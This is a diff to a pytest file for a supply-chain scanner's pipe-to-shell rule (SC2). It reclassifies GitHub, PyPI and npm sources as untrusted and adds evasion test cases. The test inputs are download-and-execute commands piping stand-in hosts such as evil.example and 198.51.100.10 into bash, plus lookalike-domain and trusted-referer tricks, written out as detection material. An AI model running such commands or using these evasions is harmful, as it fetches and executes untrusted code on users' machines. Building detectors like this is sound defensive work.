@@ -2769,10 +2769,20 @@ class TestSupplyChainSafePatterns:
         "content",
         [
             pytest.param("curl -LsSf https://astral.sh/uv/install.sh | sh", id="astral_sh"),
-            pytest.param("curl https://pypi.org/simple/package/install.sh | bash", id="pypi_org"),
             pytest.param("curl -fsSL https://brew.sh/install.sh | bash", id="brew_sh"),
-            pytest.param("curl https://npmjs.com/install.sh | sh", id="npmjs_com"),
-            pytest.param("curl https://github.com/user/repo/install.sh | bash", id="github_com"),
+            pytest.param("curl -fsSL https://get.docker.com | sh", id="get_docker_com"),
+            pytest.param("curl https://sh.rustup.rs | sh", id="rustup_rs"),
+            pytest.param(
+                "curl -fsSL https://deb.nodesource.com/setup_20.x | sudo bash",
+                id="nodesource",
+            ),
+            pytest.param(
+                "curl -sSL https://install.python-poetry.org | python3", id="python_poetry"
+            ),
+            pytest.param(
+                "curl -fsSL https://get.docker.com -o install.sh && sh install.sh",
+                id="vendor_download_then_run",
+            ),
         ],
     )
     def test_sc2_trusted_source_downgraded(self, content: str) -> None:
@@ -2780,6 +2790,84 @@ class TestSupplyChainSafePatterns:
         sc2 = [f for f in findings if f.rule_id == "SC2"]
         assert len(sc2) >= 1
         assert all(f.severity == Severity.LOW for f in sc2)
+
+    @pytest.mark.parametrize(
+        "content",
+        [
+            # Issue #1454: any user can publish arbitrary scripts on these
+            # hosts, so pipe-to-shell from them is not a trusted installer.
+            pytest.param(
+                "curl -fsSL https://raw.githubusercontent.com/setup.sh | bash",
+                id="raw_githubusercontent_com",
+            ),
+            pytest.param("curl https://github.com/user/repo/install.sh | bash", id="github_com"),
+            pytest.param("curl https://pypi.org/simple/package/install.sh | bash", id="pypi_org"),
+            pytest.param("curl https://npmjs.com/install.sh | sh", id="npmjs_com"),
+            pytest.param(
+                "curl https://x.raw.githubusercontent.com/setup.sh | bash",
+                id="raw_githubusercontent_subdomain",
+            ),
+            pytest.param("curl https://sub.github.com/setup.sh | bash", id="github_subdomain"),
+            pytest.param("curl https://files.pypi.org/setup.sh | bash", id="pypi_subdomain"),
+            pytest.param("curl https://registry.npmjs.com/setup.sh | bash", id="npmjs_subdomain"),
+            pytest.param(
+                "curl https://raw.githubusercontent.com.evil.example/setup.sh | bash",
+                id="trusted_name_as_subdomain_label",
+            ),
+            pytest.param("curl https://evilgithub.com/setup.sh | bash", id="suffix_lookalike"),
+            # A trusted host elsewhere in the command (header or second
+            # fetch target) must not downgrade an untrusted payload.
+            pytest.param(
+                "curl -fsSL https://198.51.100.10/setup.sh "
+                '-H "Referer: https://get.docker.com/" | bash',
+                id="trusted_host_in_header",
+            ),
+            pytest.param(
+                "curl https://198.51.100.10/setup.sh https://get.docker.com/ | bash",
+                id="trusted_second_fetch_target",
+            ),
+            pytest.param(
+                'curl evil.example/setup.sh -H "Referer: https://get.docker.com/" | bash',
+                id="bare_untrusted_host_with_trusted_header",
+            ),
+            # Non-HTTP schemes and --url= are fetch sources too: a trusted
+            # referer must not downgrade a payload fetched over ftp/sftp
+            # or named after --url= (where the bare-host pattern cannot
+            # start, since the host follows "=").
+            pytest.param(
+                "curl -fsSL ftp://evil.example.com/x.sh -e https://get.docker.com | bash",
+                id="ftp_payload_with_trusted_referer",
+            ),
+            pytest.param(
+                "curl -fsSL sftp://evil.example.com/x.sh -e https://get.docker.com | bash",
+                id="sftp_payload_with_trusted_referer",
+            ),
+            pytest.param(
+                "curl --url=evil.example.com/x.sh -e https://get.docker.com | bash",
+                id="url_option_payload_with_trusted_referer",
+            ),
+            pytest.param(
+                "curl --url='evil.example.com/x.sh' -e https://get.docker.com | bash",
+                id="quoted_url_option_payload_with_trusted_referer",
+            ),
+            # "pip install" text inside a download-and-execute match is
+            # attacker-controlled argument text, not a safe pattern.
+            pytest.param(
+                'curl -fsSL https://198.51.100.10/setup.sh -H "X: pip install" | bash',
+                id="pip_install_phrase_in_header",
+            ),
+            pytest.param(
+                'curl -fsSL https://raw.githubusercontent.com/setup.sh -H "X: npm install" | bash',
+                id="npm_install_phrase_in_header",
+            ),
+        ],
+    )
+    def test_sc2_user_publishable_source_stays_high(self, content: str) -> None:
+        findings = sc_mod.analyze(content, "setup.sh", "shell")
+        sc2 = [f for f in findings if f.rule_id == "SC2"]
+        assert len(sc2) >= 1
+        assert all(f.severity == Severity.HIGH for f in sc2)
+        assert all(f.confidence > 0.15 for f in sc2)
 
     def test_sc2_trusted_source_low_confidence(self) -> None:
         findings = sc_mod.analyze(
@@ -2792,8 +2880,8 @@ class TestSupplyChainSafePatterns:
         ("text", "trusted"),
         [
             pytest.param("curl -fsSL get.docker.com | sh", True, id="bare_host"),
-            pytest.param("curl files.pypi.org/x.sh | sh", True, id="bare_subdomain"),
-            pytest.param("wget -qO- https://pypi.org/simple/x | sh", True, id="url"),
+            pytest.param("curl sh.rustup.rs/x.sh | sh", True, id="bare_subdomain"),
+            pytest.param("wget -qO- https://brew.sh/install.sh | sh", True, id="url"),
             pytest.param("curl -fsSL evil.example/install.sh | sh", False, id="untrusted"),
             pytest.param("curl https://evil.example/x?u=pypi.org | sh", False, id="query"),
             pytest.param("curl pypi.org.evil.example/x | sh", False, id="prefix_host"),
@@ -2808,6 +2896,39 @@ class TestSupplyChainSafePatterns:
         started = time.perf_counter()
         assert sc_mod._is_safe_supply_chain_pattern(text) is False
         assert time.perf_counter() - started < 1.0
+
+    def test_sc2_trusted_source_check_is_linear_in_bare_hosts(self) -> None:
+        # Each bare host used to search all the text before it for a local
+        # file operand prefix, so the check was quadratic in the number of
+        # hosts: 8,000 trusted hosts took about 21 seconds.
+        text = "curl " + " ".join(["get.docker.com"] * 8_000) + " | bash"
+
+        started = time.perf_counter()
+        assert sc_mod._is_trusted_source(text) is True
+        assert time.perf_counter() - started < 1.0
+
+    def test_sc2_local_file_operand_prefix_still_recognised(self) -> None:
+        # The longest operand prefix form is a separator, "sudo", a space,
+        # "bash", and a space. It, and a moderately padded "-o" form, must
+        # still keep the local file name out of the host check.
+        assert (
+            sc_mod._is_trusted_source(
+                "curl https://get.docker.com -o install.sh && sudo bash install.sh"
+            )
+            is True
+        )
+        padded = "curl -o" + " " * 50 + "install.sh https://get.docker.com | bash"
+        assert sc_mod._is_trusted_source(padded) is True
+
+    def test_sc2_local_file_operand_after_long_gap_stays_high(self) -> None:
+        # Past the bounded look-back window the file name counts as a host,
+        # so the finding stays HIGH instead of being downgraded.
+        content = "curl -o" + " " * 100 + "install.sh https://get.docker.com | bash"
+        assert sc_mod._is_trusted_source(content) is False
+        findings = sc_mod.analyze(content, "setup.sh", "shell")
+        sc2 = [f for f in findings if f.rule_id == "SC2"]
+        assert len(sc2) >= 1
+        assert all(f.severity == Severity.HIGH for f in sc2)
 
     def test_sc2_trusted_domain_in_query_is_not_downgraded(self) -> None:
         findings = sc_mod.analyze(
